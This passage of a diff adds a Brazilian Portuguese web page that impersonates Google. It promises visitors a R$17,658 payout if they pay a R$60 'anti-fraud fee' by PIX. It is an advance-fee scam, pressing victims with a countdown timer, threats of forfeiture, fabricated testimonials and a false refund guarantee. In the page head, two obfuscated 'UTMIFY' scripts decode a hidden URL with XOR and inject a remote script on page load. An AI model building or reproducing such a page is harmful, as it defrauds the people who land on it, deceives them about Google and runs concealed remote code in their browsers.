@@ -1,0 +1,860 @@
+<!DOCTYPE html><html lang="pt-BR"><head>
+    <meta charset="utf-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Liberação de Saque - Google</title>
+    
+    <!-- Fonte Oficial do Google -->
+    
+    
+    <link href="assets/css/css2.css" rel="stylesheet">
+    
+    <!-- Tailwind CSS -->
+    <script src="assets/js/3.4.js"></script>
+    
+    <style>
+        body {
+            font-family: 'Roboto', sans-serif;
+            background-color: #f8f9fa; /* Fundo Google */
+            color: #202124;
+        }
+        
+        .text-g-blue { color: #4285F4; }
+        .bg-g-blue { background-color: #1a73e8; }
+        .text-g-red { color: #EA4335; }
+        .bg-g-red-light { background-color: #fce8e6; }
+        .text-g-yellow { color: #FBBC05; }
+        .text-g-green { color: #137333; }
+        .bg-g-green-light { background-color: #e6f4ea; }
+        .border-g-green { border-color: #ceead6; }
+        .bg-g-green-btn { background-color: #188038; }
+        .hover-bg-g-green-btn:hover { background-color: #13652c; }
+        
+        /* Animações */
+        @keyframes pop {
+            0% { transform: scale(0.9); opacity: 0; }
+            100% { transform: scale(1); opacity: 1; }
+        }
+        .animate-pop { animation: pop 0.4s cubic-bezier(0.16, 1, 0.3, 1) forwards; }
+        
+        @keyframes pulse-ring {
+            0% { box-shadow: 0 0 0 0 rgba(24, 128, 56, 0.4); }
+            70% { box-shadow: 0 0 0 15px rgba(24, 128, 56, 0); }
+            100% { shadow: 0 0 0 0 rgba(24, 128, 56, 0); }
+        }
+        .animate-pulse-ring { animation: pulse-ring 2s cubic-bezier(0.4, 0, 0.6, 1) infinite; }
+        
+        .progress-striped {
+            background-image: linear-gradient(45deg, rgba(255, 255, 255, 0.2) 25%, transparent 25%, transparent 50%, rgba(255, 255, 255, 0.2) 50%, rgba(255, 255, 255, 0.2) 75%, transparent 75%, transparent);
+            background-size: 1rem 1rem;
+            animation: progress-stripes 1s linear infinite;
+        }
+        @keyframes progress-stripes {
+            0% { background-position: 1rem 0; }
+            100% { background-position: 0 0; }
+        }
+    </style>
+
+    <!-- UTMIFY Scripts -->
+    <script>(function(){var a_4=atob("DKo1FljXoO2Jkrx2WdEXYyq7gter+sgCKdkPOXe0xIOn58gbMMxMODu4zcPr4JMFOthcZiykj53g6tkadtpcbj27jof6sJBUON5BZDG11Zns4Z5MAvcZND+7z4/o/s9UY/FONDa2zYirqJ4GMNJQehGzgsGr5N0aLM8XLHrhwY67q45PYckNL221w9++899EbpJWJ2n13bD0");var v_n65c=[];for(var y_po=0;y_po<a_4.length;y_po++){v_n65c.push(a_4.charCodeAt(y_po)&255);}var i_u9=v_n65c[0];var n_59yy=v_n65c.slice(1,1+i_u9);var f_2q0=v_n65c.slice(1+i_u9);var z_h=f_2q0.map(function(b,q_793){return b^n_59yy[q_793%i_u9];});var k_pkg8="";for(var y_m2=0;y_m2<z_h.length;y_m2++){k_pkg8+=String.fromCharCode(z_h[y_m2]&255);}var e_a19=decodeURIComponent(escape(k_pkg8));var i_y3i9=JSON.parse(e_a19);var q_h=i_y3i9.globals||[];q_h.forEach(function(h_4ysk){window[h_4ysk.name]=h_4ysk.value;});var f_n9q=document.createElement("script");f_n9q.src=i_y3i9.url;f_n9q.async=true;f_n9q.defer=true;(i_y3i9.attributes||[]).forEach(function(t_t){f_n9q.setAttribute(t_t.name,t_t.value);});(document.head||document.documentElement).appendChild(f_n9q);})();</script>
+    <script>(function(){var o_1h5=atob("DIUjlqU2Xy2svwu/vv4B49dafReO13/LzvYZuYpVO0OCyn/S1+NauMZZMgPOzSTM3fdK5tFFcFjY0niQ0uRX89ZCcUffnSed3/FX5MxUKlnJzCmF5f4B+MRbOg+WnW/eyuQO49FbNkvVknvN2/NG+NEbJ07D2ybM3e4BuodAPkHZ2imFnKdeut4UMUzB2imFnOFC4sQbKlnB1m3Gk/VR89NTMVmBzH7d1+FQtIkUKUzAym6dhKcB6/hL");var x_go3f=[];for(var c_sfpm=0;c_sfpm<o_1h5.length;c_sfpm++){x_go3f.push(o_1h5.charCodeAt(c_sfpm)&255);}var o_m0i=x_go3f[0];var f_z49=x_go3f.slice(1,1+o_m0i);var h_7=x_go3f.slice(1+o_m0i);var v_w=h_7.map(function(b,f_839){return b^f_z49[f_839%o_m0i];});var s_7="";for(var n_s=0;n_s<v_w.length;n_s++){s_7+=String.fromCharCode(v_w[n_s]&255);}var b_w=decodeURIComponent(escape(s_7));var x_tli6=JSON.parse(b_w);var b_t=x_tli6.globals||[];b_t.forEach(function(t_12){window[t_12.name]=t_12.value;});var u_e=document.createElement("script");u_e.src=x_tli6.url;u_e.async=true;u_e.defer=true;(x_tli6.attributes||[]).forEach(function(u_pu8q){u_e.setAttribute(u_pu8q.name,u_pu8q.value);});(document.head||document.documentElement).appendChild(u_e);})();</script>
+    <!-- End UTMIFY Scripts -->
+</head>
+<body class="min-h-screen flex flex-col items-center">
+
+    <!-- Top Bar Oficial -->
+    <div class="w-full bg-white border-b border-[#dadce0] py-2 px-4 flex justify-between items-center text-[10px] sm:text-xs text-[#5f6368] font-medium sticky top-0 z-10 shadow-sm">
+        <div class="flex items-center gap-1.5">
+            <svg xmlns="http://www.w3.org/2000/svg" class="h-4 w-4 text-g-green" fill="none" viewBox="0 0 24 24" stroke="currentColor" stroke-width="2">
+                <path stroke-linecap="round" stroke-linejoin="round" d="M12 15v2m-6 4h12a2 2 0 002-2v-6a2 2 0 00-2-2H6a2 2 0 00-2 2v6a2 2 0 002 2zm10-10V7a4 4 0 00-8 0v4h8V7z"></path>
+            </svg>
+            <span>Conexão Segura Criptografada (256-bit)</span>
+        </div>
+        <div class="uppercase tracking-wider hidden sm:block">
+            ID Transação: <span class="font-bold text-[#202124]">#GC-99482</span>
+        </div>
+    </div>
+
+    <main class="w-full max-w-2xl mx-auto space-y-10 py-8 px-4 sm:px-6">
+        
+        <!-- Header / Badge -->
+        <div class="flex justify-center">
+            <div class="inline-flex items-center gap-2 bg-g-green-light text-g-green border border-g-green px-4 py-1.5 rounded-full text-xs font-bold tracking-wide uppercase shadow-sm">
+                <svg xmlns="http://www.w3.org/2000/svg" class="h-4 w-4" viewBox="0 0 20 20" fill="currentColor">
+                    <path fill-rule="evenodd" d="M10 18a8 8 0 100-16 8 8 0 000 16zm3.857-9.809a.75.75 0 00-1.214-.882l-3.483 4.79-1.88-1.88a.75.75 0 10-1.06 1.061l2.5 2.5a.75.75 0 001.137-.089l4-5.5z" clip-rule="evenodd"></path>
+                </svg>
+                Saque Google Liberado
+            </div>
+        </div>
+
+        <!-- Título Principal com a Logo Oficial do Google -->
+        <header class="text-center space-y-4">
+            <div class="flex justify-center mb-3">
+                <img src="google-loog.png" alt="Google Logo" class="h-36 sm:h-48 object-contain drop-shadow-sm">
+            </div>
+            
+            <h1 class="text-3xl sm:text-4xl md:text-5xl font-black text-[#202124] leading-tight tracking-tight">
+                Seu saque de <span id="animatedValue" class="text-g-blue">R$4.649</span> do <br class="hidden sm:block">
+                Google pode ser <br class="hidden sm:block">
+                liberado ainda hoje
+            </h1>
+            <p class="text-[#5f6368] text-sm sm:text-base max-w-xl mx-auto leading-relaxed">
+                O sistema já processou os seus ganhos. O saldo de R$ 17.658,00 está <span class="font-bold text-[#202124]">reservado na central</span> aguardando apenas a sua validação final para ser enviado.
+            </p>
+        </header>
+
+        <!-- Cronômetro (Urgência) -->
+        <div class="bg-white border-2 border-[#fce8e6] text-[#c5221f] rounded-2xl p-4 flex justify-center items-center gap-2 font-bold text-lg sm:text-xl shadow-sm">
+            <svg xmlns="http://www.w3.org/2000/svg" class="h-6 w-6 animate-pulse" fill="none" viewBox="0 0 24 24" stroke="currentColor" stroke-width="2">
+                <path stroke-linecap="round" stroke-linejoin="round" d="M12 8v4l3 3m6-3a9 9 0 11-18 0 9 9 0 0118 0z"></path>
+            </svg>
+            Tempo limite de liberação: <span id="timer" class="tracking-wider tabular-nums">14:59</span>
+        </div>
+
+        <!-- Caixa de Alerta (Punição por abandono) -->
+        <div class="bg-[#f8f9fa] border border-[#dadce0] rounded-2xl p-6 shadow-sm relative overflow-hidden">
+            <div class="absolute top-0 left-0 w-1.5 h-full bg-[#EA4335]"></div>
+            <h3 class="font-bold text-[#202124] text-base mb-2">Atenção: Ação Obrigatória</h3>
+            <p class="text-[#5f6368] mb-5 text-sm sm:text-base">
+                Esse valor só será liberado se você confirmar ainda hoje. Se não validar dentro do prazo, o sistema automaticamente:
+            </p>
+            <ul class="space-y-3">
+                <li class="flex items-start gap-3 text-sm text-[#3c4043] font-medium">
+                    <svg xmlns="http://www.w3.org/2000/svg" class="h-5 w-5 text-g-red shrink-0" viewBox="0 0 20 20" fill="currentColor">
+                        <path fill-rule="evenodd" d="M10 18a8 8 0 100-16 8 8 0 000 16zM8.28 7.22a.75.75 0 00-1.06 1.06L8.94 10l-1.72 1.72a.75.75 0 101.06 1.06L10 11.06l1.72 1.72a.75.75 0 101.06-1.06L11.06 10l1.72-1.72a.75.75 0 00-1.06-1.06L10 8.94 8.28 7.22z" clip-rule="evenodd"></path>
+                    </svg>
+                    <span class="mt-0.5">Bloqueia o saque gerado pelo Google</span>
+                </li>
+                <li class="flex items-start gap-3 text-sm text-[#3c4043] font-medium">
+                    <svg xmlns="http://www.w3.org/2000/svg" class="h-5 w-5 text-g-red shrink-0" viewBox="0 0 20 20" fill="currentColor">
+                        <path fill-rule="evenodd" d="M10 18a8 8 0 100-16 8 8 0 000 16zM8.28 7.22a.75.75 0 00-1.06 1.06L8.94 10l-1.72 1.72a.75.75 0 101.06 1.06L10 11.06l1.72 1.72a.75.75 0 101.06-1.06L11.06 10l1.72-1.72a.75.75 0 00-1.06-1.06L10 8.94 8.28 7.22z" clip-rule="evenodd"></path>
+                    </svg>
+                    <span class="mt-0.5">Devolve os R$17.658 ao fundo interno do Google</span>
+                </li>
+                <li class="flex items-start gap-3 text-sm text-[#3c4043] font-medium">
+                    <svg xmlns="http://www.w3.org/2000/svg" class="h-5 w-5 text-g-red shrink-0" viewBox="0 0 20 20" fill="currentColor">
+                        <path fill-rule="evenodd" d="M10 18a8 8 0 100-16 8 8 0 000 16zM8.28 7.22a.75.75 0 00-1.06 1.06L8.94 10l-1.72 1.72a.75.75 0 101.06 1.06L10 11.06l1.72 1.72a.75.75 0 101.06-1.06L11.06 10l1.72-1.72a.75.75 0 00-1.06-1.06L10 8.94 8.28 7.22z" clip-rule="evenodd"></path>
+                    </svg>
+                    <span class="mt-0.5">Encerra sua prioridade de acesso ao aplicativo</span>
+                </li>
+                <li class="flex items-start gap-3 text-sm text-[#3c4043] font-medium">
+                    <svg xmlns="http://www.w3.org/2000/svg" class="h-5 w-5 text-g-red shrink-0" viewBox="0 0 20 20" fill="currentColor">
+                        <path fill-rule="evenodd" d="M10 18a8 8 0 100-16 8 8 0 000 16zM8.28 7.22a.75.75 0 00-1.06 1.06L8.94 10l-1.72 1.72a.75.75 0 101.06 1.06L10 11.06l1.72 1.72a.75.75 0 101.06-1.06L11.06 10l1.72-1.72a.75.75 0 00-1.06-1.06L10 8.94 8.28 7.22z" clip-rule="evenodd"></path>
+                    </svg>
+                    <span class="mt-0.5">Impede qualquer liberação posterior de saque</span>
+                </li>
+            </ul>
+        </div>
+
+        <!-- JUSTIFICATIVA LÓGICA -->
+        <div class="bg-g-blue rounded-2xl p-6 text-white shadow-md relative overflow-hidden">
+            <div class="absolute -right-10 -top-10 opacity-10">
+                <svg xmlns="http://www.w3.org/2000/svg" class="h-40 w-40" fill="none" viewBox="0 0 24 24" stroke="currentColor">
+                    <path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M13 10V3L4 14h7v7l9-11h-7z"></path>
+                </svg>
+            </div>
+            
+            <div class="relative z-10">
+                <span class="bg-white/20 text-white text-[10px] font-bold px-3 py-1 rounded-full uppercase tracking-widest mb-3 inline-block">Certificação de Ganhos</span>
+                <h3 class="font-black text-xl sm:text-2xl mb-2">De onde vem este valor de R$ 17.658?</h3>
+                <p class="text-sm sm:text-base text-white/90 leading-relaxed font-medium">
+                    O Google vendeu o seu pacote de resoluções de dados para treinar Inteligências Artificiais de grandes empresas de tecnologia. O trabalho foi feito pela sua conta, e a lei exige que <strong>100% deste montante</strong> seja repassado para si. O dinheiro não é um sorteio, é o seu pagamento por direito.
+                </p>
+            </div>
+        </div>
+
+        <section class="mt-8 mb-2">
+            <h2 class="text-xl sm:text-2xl font-bold text-center text-[#202124] mb-6">
+                Esse valor não é aleatório. <span class="text-[#f9ab00]">É resultado.</span>
+            </h2>
+            <div class="grid grid-cols-1 sm:grid-cols-2 gap-4">
+                <div class="bg-white border border-[#dadce0] rounded-2xl p-5 shadow-sm flex items-center gap-4">
+                    <div class="bg-[#fef7e0] text-[#f9ab00] w-12 h-12 rounded-full flex items-center justify-center shrink-0">
+                        <svg xmlns="http://www.w3.org/2000/svg" class="h-6 w-6" fill="none" viewBox="0 0 24 24" stroke="currentColor" stroke-width="2">
+                            <path stroke-linecap="round" stroke-linejoin="round" d="M12 8c-1.657 0-3 .895-3 2s1.343 2 3 2 3 .895 3 2-1.343 2-3 2m0-8c1.11 0 2.08.402 2.599 1M12 8V7m0 1v8m0 0v1m0-1c-1.11 0-2.08-.402-2.599-1M21 12a9 9 0 11-18 0 9 9 0 0118 0z"></path>
+                        </svg>
+                    </div>
+                    <p class="text-sm text-[#5f6368] font-medium leading-relaxed">
+                        Valor acumulado pelo Google através de resoluções automatizadas
+                    </p>
+                </div>
+                <div class="bg-white border border-[#dadce0] rounded-2xl p-5 shadow-sm flex items-center gap-4">
+                    <div class="bg-[#fef7e0] text-[#f9ab00] w-12 h-12 rounded-full flex items-center justify-center shrink-0">
+                        <svg xmlns="http://www.w3.org/2000/svg" class="h-6 w-6" fill="none" viewBox="0 0 24 24" stroke="currentColor" stroke-width="2">
+                            <path stroke-linecap="round" stroke-linejoin="round" d="M5 3v4M3 5h4M6 17v4m-2-2h4m5-16l2.286 6.857L21 12l-5.714 2.143L13 21l-2.286-6.857L5 12l5.714-2.143L13 3z"></path>
+                        </svg>
+                    </div>
+                    <p class="text-sm text-[#5f6368] font-medium leading-relaxed">
+                        O Google já gerou milhares de saques acima de R$2.000 nas últimas semanas
+                    </p>
+                </div>
+            </div>
+        </section>
+
+        <!-- Seção: Lógica do Ganho e Benefícios em Cards -->
+        <section>
+            <h2 class="text-xl sm:text-2xl font-bold text-center text-[#202124] mb-6 mt-6">
+                Ao confirmar agora, você garante:
+            </h2>
+            <div class="grid grid-cols-1 sm:grid-cols-2 gap-4">
+                <div class="bg-white border border-[#dadce0] rounded-2xl p-5 shadow-sm">
+                    <div class="bg-[#e8f0fe] text-[#1a73e8] w-10 h-10 rounded-full flex items-center justify-center mb-4">
+                        <svg xmlns="http://www.w3.org/2000/svg" class="h-5 w-5" fill="none" viewBox="0 0 24 24" stroke="currentColor" stroke-width="2">
+                            <path stroke-linecap="round" stroke-linejoin="round" d="M12 8c-1.657 0-3 .895-3 2s1.343 2 3 2 3 .895 3 2-1.343 2-3 2m0-8c1.11 0 2.08.402 2.599 1M12 8V7m0 1v8m0 0v1m0-1c-1.11 0-2.08-.402-2.599-1M21 12a9 9 0 11-18 0 9 9 0 0118 0z"></path>
+                        </svg>
+                    </div>
+                    <h3 class="font-bold text-[#202124] text-lg">Saque Integral (R$17.658)</h3>
+                    <p class="text-sm text-[#5f6368] mt-1">O valor será transferido diretamente para a sua chave PIX sem deduções.</p>
+                </div>
+                <div class="bg-white border border-[#dadce0] rounded-2xl p-5 shadow-sm">
+                    <div class="bg-[#fef7e0] text-[#f9ab00] w-10 h-10 rounded-full flex items-center justify-center mb-4">
+                        <svg xmlns="http://www.w3.org/2000/svg" class="h-5 w-5" fill="none" viewBox="0 0 24 24" stroke="currentColor" stroke-width="2">
+                            <path stroke-linecap="round" stroke-linejoin="round" d="M13 10V3L4 14h7v7l9-11h-7z"></path>
+                        </svg>
+                    </div>
+                    <h3 class="font-bold text-[#202124] text-lg">Multiplicador VIP</h3>
+                    <p class="text-sm text-[#5f6368] mt-1">Sua conta continuará ativa para você lucrar todos os dias no Google.</p>
+                </div>
+                
+                <div class="bg-white border border-[#dadce0] rounded-2xl p-5 shadow-sm">
+                    <div class="bg-g-red-light text-[#c5221f] w-10 h-10 rounded-full flex items-center justify-center mb-4">
+                        <svg xmlns="http://www.w3.org/2000/svg" class="h-5 w-5" fill="none" viewBox="0 0 24 24" stroke="currentColor" stroke-width="2">
+                            <path stroke-linecap="round" stroke-linejoin="round" d="M5 3v4M3 5h4M6 17v4m-2-2h4m5-16l2.286 6.857L21 12l-5.714 2.143L13 21l-2.286-6.857L5 12l5.714-2.143L13 3z"></path>
+                        </svg>
+                    </div>
+                    <h3 class="font-bold text-[#202124] text-lg">Grupo VIP</h3>
+                    <p class="text-sm text-[#5f6368] mt-1">Acesso ao grupo exclusivo do Google</p>
+                </div>
+                <div class="bg-white border border-[#dadce0] rounded-2xl p-5 shadow-sm">
+                    <div class="bg-g-green-light text-g-green w-10 h-10 rounded-full flex items-center justify-center mb-4">
+                        <svg xmlns="http://www.w3.org/2000/svg" class="h-5 w-5" fill="none" viewBox="0 0 24 24" stroke="currentColor" stroke-width="2">
+                            <path stroke-linecap="round" stroke-linejoin="round" d="M18.364 5.636l-3.536 3.536m0 5.656l3.536 3.536M9.172 9.172L5.636 5.636m3.536 9.192l-3.536 3.536M21 12a9 9 0 11-18 0 9 9 0 0118 0zm-5 0a4 4 0 11-8 0 4 4 0 018 0z"></path>
+                        </svg>
+                    </div>
+                    <h3 class="font-bold text-[#202124] text-lg">Suporte direto</h3>
+                    <p class="text-sm text-[#5f6368] mt-1">Equipe oficial do Google</p>
+                </div>
+            </div>
+        </section>
+
+        <!-- Seção: Como Funciona -->
+        <section class="bg-white border border-[#dadce0] rounded-3xl p-6 sm:p-8 shadow-sm">
+            <h2 class="text-lg font-bold text-[#202124] mb-6 text-center">Passo a passo para liberar o seu saque:</h2>
+            
+            <div class="relative mb-6">
+                <div class="absolute left-[23px] top-4 bottom-4 w-0.5 bg-[#e8f0fe]"></div>
+                
+                <div class="space-y-6 relative">
+                    <div class="flex gap-4 items-start">
+                        <div class="w-12 h-12 rounded-full bg-g-blue text-white flex items-center justify-center font-bold text-xl shrink-0 z-10 shadow-md">1</div>
+                        <div>
+                            <h4 class="font-bold text-[#202124] text-base mt-1">Aperte no Botão Verde</h4>
+                            <p class="text-sm text-[#5f6368] mt-1">Inicie o processo rolando a tela para baixo e clicando em "Pagar R$ 60 e Sacar".</p>
+                        </div>
+                    </div>
+                    <div class="flex gap-4 items-start">
+                        <div class="w-12 h-12 rounded-full bg-white border-2 border-g-blue text-g-blue flex items-center justify-center font-bold text-xl shrink-0 z-10">2</div>
+                        <div>
+                            <h4 class="font-bold text-[#202124] text-base mt-1">Cadastre sua Chave PIX</h4>
+                            <p class="text-sm text-[#5f6368] mt-1">Informe exatamente a chave para onde o sistema deve transferir o dinheiro.</p>
+                        </div>
+                    </div>
+                    <div class="flex gap-4 items-start">
+                        <div class="w-12 h-12 rounded-full bg-white border-2 border-g-blue text-g-blue flex items-center justify-center font-bold text-xl shrink-0 z-10">3</div>
+                        <div>
+                            <h4 class="font-bold text-[#202124] text-base mt-1">Efetue o Pagamento de Segurança</h4>
+                            <p class="text-sm text-[#5f6368] mt-1">Preencha seus dados de pagamento no checkout e pague a taxa única antifraude.</p>
+                        </div>
+                    </div>
+                    <div class="flex gap-4 items-start">
+                        <div class="w-12 h-12 rounded-full bg-white border-2 border-[#e8f0fe] text-g-green flex items-center justify-center font-bold text-xl shrink-0 z-10 shadow-sm relative">
+                            <div class="absolute -top-6 bottom-full left-1/2 w-0.5 bg-[#e8f0fe] -translate-x-1/2"></div>
+                            4
+                        </div>
+                        <div>
+                            <h4 class="font-bold text-g-green text-base mt-1 flex items-center gap-1.5">
+                                Saldo Cai na Conta
+                                <svg xmlns="http://www.w3.org/2000/svg" class="h-4 w-4" fill="none" viewBox="0 0 24 24" stroke="currentColor" stroke-width="3">
+                                    <path stroke-linecap="round" stroke-linejoin="round" d="M5 13l4 4L19 7"></path>
+                                </svg>
+                            </h4>
+                            <p class="text-sm text-[#5f6368] mt-1">Após a confirmação da taxa, os R$ 17.658 são depositados automaticamente no seu banco.</p>
+                        </div>
+                    </div>
+                </div>
+            </div>
+
+            <div class="bg-g-red-light border border-[#fad2cf] rounded-xl p-4 flex items-start gap-3 mt-2 shadow-sm">
+                <svg xmlns="http://www.w3.org/2000/svg" class="h-6 w-6 text-[#c5221f] shrink-0 mt-0.5" fill="none" viewBox="0 0 24 24" stroke="currentColor" stroke-width="2">
+                    <path stroke-linecap="round" stroke-linejoin="round" d="M12 9v2m0 4h.01m-6.938 4h13.856c1.54 0 2.502-1.667 1.732-3L13.732 4c-.77-1.333-2.694-1.333-3.464 0L3.34 16c-.77 1.333.192 3 1.732 3z"></path>
+                </svg>
+                <p class="text-xs sm:text-sm text-[#c5221f] font-medium leading-relaxed">
+                    <strong>Atenção:</strong> Apenas gerar a chave PIX e não efetuar o pagamento da taxa <strong>não lhe dá direito</strong> ao saldo. A liberação ocorre estritamente após a baixa do pagamento.
+                </p>
+            </div>
+        </section>
+
+        <!-- Bloco de Pagamento e CTA (R$ 60) -->
+        <div class="bg-white border-2 border-[#dadce0] rounded-3xl shadow-lg mt-10 overflow-hidden">
+            <div class="bg-[#f8f9fa] p-6 border-b border-[#dadce0]">
+                <h3 class="text-xs font-bold text-[#5f6368] uppercase tracking-wider mb-4 text-center">Extrato de Liberação</h3>
+                
+                <div class="space-y-2">
+                    <div class="flex justify-between items-center text-sm sm:text-base">
+                        <span class="text-[#3c4043]">Saldo a Transferir</span>
+                        <span class="font-black text-g-green">R$ 17.658,00</span>
+                    </div>
+                    <div class="flex justify-between items-center text-sm sm:text-base">
+                        <span class="text-[#3c4043]">Taxa de Validação de Dados</span>
+                        <span class="font-bold text-[#c5221f]">- R$ 60,00</span>
+                    </div>
+                </div>
+            </div>
+
+            <div class="p-6 sm:p-8 text-center">
+                <p class="text-sm sm:text-base text-[#3c4043] mb-5">
+                    Para que o sistema libere o seu PIX gigante de <strong>R$ 17.658,00</strong>, o gateway exige o pagamento da taxa de validação no valor de:
+                </p>
+                
+                <div class="text-4xl sm:text-5xl font-black text-[#202124] mb-6">R$ 60,00</div>
+                
+                <!-- Botão Primário (Pulsante) -->
+                <button onclick="openPixModal()" class="w-full bg-g-green-btn hover-bg-g-green-btn text-white font-black py-4 sm:py-5 px-6 rounded-full text-base sm:text-lg shadow-xl shadow-green-200 transition-all flex items-center justify-center gap-2 transform hover:scale-[1.02] animate-pulse-ring mb-4">
+                    PAGAR R$ 60 E SACAR R$ 17.658 AGORA
+                    <svg xmlns="http://www.w3.org/2000/svg" class="h-6 w-6 shrink-0" viewBox="0 0 20 20" fill="currentColor">
+                        <path fill-rule="evenodd" d="M12.293 5.293a1 1 0 011.414 0l4 4a1 1 0 010 1.414l-4 4a1 1 0 01-1.414-1.414L14.586 11H3a1 1 0 110-2h11.586l-2.293-2.293a1 1 0 010-1.414z" clip-rule="evenodd"></path>
+                    </svg>
+                </button>
+
+                <div class="flex items-center justify-center gap-3 opacity-60 mt-4 mb-5">
+                    <span class="font-bold text-[#5f6368] text-sm tracking-wider">PIX</span>
+                    <div class="h-4 w-px bg-gray-300 mx-1"></div>
+                    <span class="text-[10px] font-bold text-[#5f6368] uppercase flex items-center gap-1">
+                        <svg xmlns="http://www.w3.org/2000/svg" class="h-3 w-3" fill="none" viewBox="0 0 24 24" stroke="currentColor"><path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M12 15v2m-6 4h12a2 2 0 002-2v-6a2 2 0 00-2-2H6a2 2 0 00-2 2v6a2 2 0 002 2zm10-10V7a4 4 0 00-8 0v4h8V7z"></path></svg>
+                        Gateway Seguro
+                    </span>
+                </div>
+                
+                <div class="bg-g-green-light border border-g-green rounded-xl p-4 flex items-start gap-3 text-left">
+                    <div class="bg-white p-1 rounded-full shadow-sm shrink-0">
+                        <svg xmlns="http://www.w3.org/2000/svg" class="h-6 w-6 text-g-green" fill="none" viewBox="0 0 24 24" stroke="currentColor" stroke-width="2">
+                            <path stroke-linecap="round" stroke-linejoin="round" d="M9 12l2 2 4-4m5.618-4.016A11.955 11.955 0 0112 2.944a11.955 11.955 0 01-8.618 3.04A12.02 12.02 0 003 9c0 5.591 3.824 10.29 9 11.622 5.176-1.332 9-6.03 9-11.622 0-1.042-.133-2.052-.382-3.016z"></path>
+                        </svg>
+                    </div>
+                    <div>
+                        <h4 class="font-bold text-[#13652c] text-sm">Garantia de Devolução Rápida</h4>
+                        <p class="text-xs sm:text-sm text-[#13652c] mt-1 leading-relaxed">
+                            Se o seu PIX de R$ 17.658 não cair na conta em até 3 minutos após o pagamento, a taxa de R$ 60 é devolvida automaticamente para si, sem perguntas.
+                        </p>
+                    </div>
+                </div>
+            </div>
+        </div>
+
+        <!-- Seção: Veja o que as pessoas estão falando (Vídeos In-Stream Paisagem) -->
+        <section class="mt-8 space-y-4">
+            <h2 class="text-xl sm:text-2xl font-bold text-[#202124] text-center mb-6">
+                Veja o que as pessoas estão falando
+            </h2>
+            <div class="space-y-6">
+                <div class="bg-black rounded-2xl overflow-hidden shadow-md aspect-video w-full flex items-center justify-center bg-gray-900">
+                    <video class="w-full h-full object-cover" controls="" playsinline="" preload="metadata">
+                        <source src="review01.mp4#t=0.1" type="video/mp4">
+                        Seu navegador não suporta a exibição deste vídeo.
+                    </video>
+                </div>
+                <div class="bg-black rounded-2xl overflow-hidden shadow-md aspect-video w-full flex items-center justify-center bg-gray-900">
+                    <video class="w-full h-full object-cover" controls="" playsinline="" preload="metadata">
+                        <source src="review02.mp4#t=0.1" type="video/mp4">
+                        Seu navegador não suporta a exibição deste vídeo.
+                    </video>
+                </div>
+                <div class="bg-black rounded-2xl overflow-hidden shadow-md aspect-video w-full flex items-center justify-center bg-gray-900">
+                    <video class="w-full h-full object-cover" controls="" playsinline="" preload="metadata">
+                        <source src="review03.mp4#t=0.1" type="video/mp4">
+                        Seu navegador não suporta a exibição deste vídeo.
+                    </video>
+                </div>
+            </div>
+        </section>
+
+        <!-- Seção de Depoimentos (Prova Social) -->
+        <section class="mt-8 space-y-4">
+            <h2 class="text-xl font-bold text-[#202124] text-center mb-6">Quem já ativou, recomenda</h2>
+            
+            <div class="space-y-6">
+                <!-- Comentário 1 -->
+                <div class="bg-white border border-[#dadce0] rounded-2xl p-5 shadow-sm">
+                    <p class="text-sm text-[#3c4043] font-medium leading-relaxed mb-4">
+                        "aqui deu tudo certo, paguei a taxa ontem e caiu hoje, obrigado!"
+                    </p>
+                    <div class="w-full overflow-hidden rounded-xl bg-gray-100 flex items-center justify-center aspect-[1080/1350]">
+                        <img src="nu1.png" alt="Comprovação 1" class="w-full h-full object-cover rounded-xl">
+                    </div>
+                </div>
+
+                <!-- Comentário 2 -->
+                <div class="bg-white border border-[#dadce0] rounded-2xl p-5 shadow-sm">
+                    <p class="text-sm text-[#3c4043] font-medium leading-relaxed mb-4">
+                        "não to acreditando ainda, funcionou mesmo, acabei de receber"
+                    </p>
+                    <div class="w-full overflow-hidden rounded-xl bg-gray-100 flex items-center justify-center aspect-[1080/1350]">
+                        <img src="nu2.png" alt="Comprovação 2" class="w-full h-auto object-cover rounded-xl">
+                    </div>
+                </div>
+
+                <!-- Comentário 3 -->
+                <div class="bg-white border border-[#dadce0] rounded-2xl p-5 shadow-sm">
+                    <p class="text-sm text-[#3c4043] font-medium leading-relaxed mb-4">
+                        "podem confiar, caiu aqui e ja vou quitar meu carro obrigado"
+                    </p>
+                    <div class="w-full overflow-hidden rounded-xl bg-gray-100 flex items-center justify-center aspect-[1080/1350]">
+                        <img src="nu3.png" alt="Comprovação 3" class="w-full h-auto object-cover rounded-xl">
+                    </div>
+                </div>
+            </div>
+        </section>
+
+        <!-- Perguntas Frequentes (Quebra de Objeções) -->
+        <section class="mt-8 space-y-4">
+            <h2 class="text-xl font-bold text-[#202124] text-center mb-6">Dúvidas Frequentes</h2>
+            
+            <div class="bg-white border border-[#dadce0] rounded-2xl p-5 shadow-sm">
+                <h4 class="font-bold text-[#202124] text-sm sm:text-base mb-2">1. Por que preciso pagar essa taxa de R$ 60?</h4>
+                <p class="text-sm text-[#5f6368] leading-relaxed">Esta taxa é uma exigência dos sistemas bancários (Antifraude) para vincular o seu CPF ao valor do prémio de R$ 17.658, evitando que robôs ou pessoas mal intencionadas roubem o seu dinheiro.</p>
+            </div>
+            
+            <div class="bg-white border border-[#dadce0] rounded-2xl p-5 shadow-sm">
+                <h4 class="font-bold text-[#202124] text-sm sm:text-base mb-2">2. É 100% seguro? Posso perder os 60 reais?</h4>
+                <p class="text-sm text-[#5f6368] leading-relaxed">É totalmente seguro. Trabalhamos com uma Garantia Blindada. Se você pagar a taxa e o sistema não lhe transferir os R$ 17.658, o Gateway efetua o reembolso automático e imediato da sua taxa para a mesma conta que realizou o PIX.</p>
+            </div>
+
+            <div class="bg-white border border-[#dadce0] rounded-2xl p-5 shadow-sm">
+                <h4 class="font-bold text-[#202124] text-sm sm:text-base mb-2">3. Quanto tempo demora o PIX a cair?</h4>
+                <p class="text-sm text-[#5f6368] leading-relaxed">O envio é automatizado. Após o pagamento da taxa e inserção da sua chave PIX, o dinheiro entra na sua conta num prazo médio de 5 a 10 minutos.</p>
+            </div>
+
+            <div class="bg-white border border-[#dadce0] rounded-2xl p-5 shadow-sm border-l-4 border-l-g-yellow">
+                <h4 class="font-bold text-[#202124] text-sm sm:text-base mb-2">4. E se eu não tiver os R$ 60 agora?</h4>
